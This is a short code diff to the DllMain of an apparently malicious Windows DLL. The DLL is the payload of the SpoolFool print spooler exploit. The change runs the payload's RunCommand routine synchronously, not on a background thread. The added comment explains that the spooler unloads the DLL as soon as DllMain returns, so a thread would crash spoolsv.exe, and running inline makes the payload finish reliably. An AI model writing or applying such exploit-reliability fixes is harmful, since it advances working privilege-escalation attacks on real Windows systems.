@@ -189,7 +189,13 @@ static DWORD WINAPI RunCommand(LPVOID lpParam)
 
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved)
 {
+    /* Run the payload synchronously inside DllMain. The SpoolFool copy-files loader
+     * (localspl!SplLoadLibraryTheCopyFileModule) frees this DLL as soon as DllMain
+     * returns, because it only wants a copy-files module entry point, which we do not
+     * export. A background thread (CreateThread) would therefore continue executing in
+     * unmapped memory and crash spoolsv.exe (faulting module: <name>_unloaded, BEX64).
+     * Doing the work inline guarantees it completes before the unload. */
     if (fdwReason == DLL_PROCESS_ATTACH)
-        CreateThread(NULL, 0, RunCommand, NULL, 0, NULL);
+        RunCommand(NULL);
     return TRUE;
 }
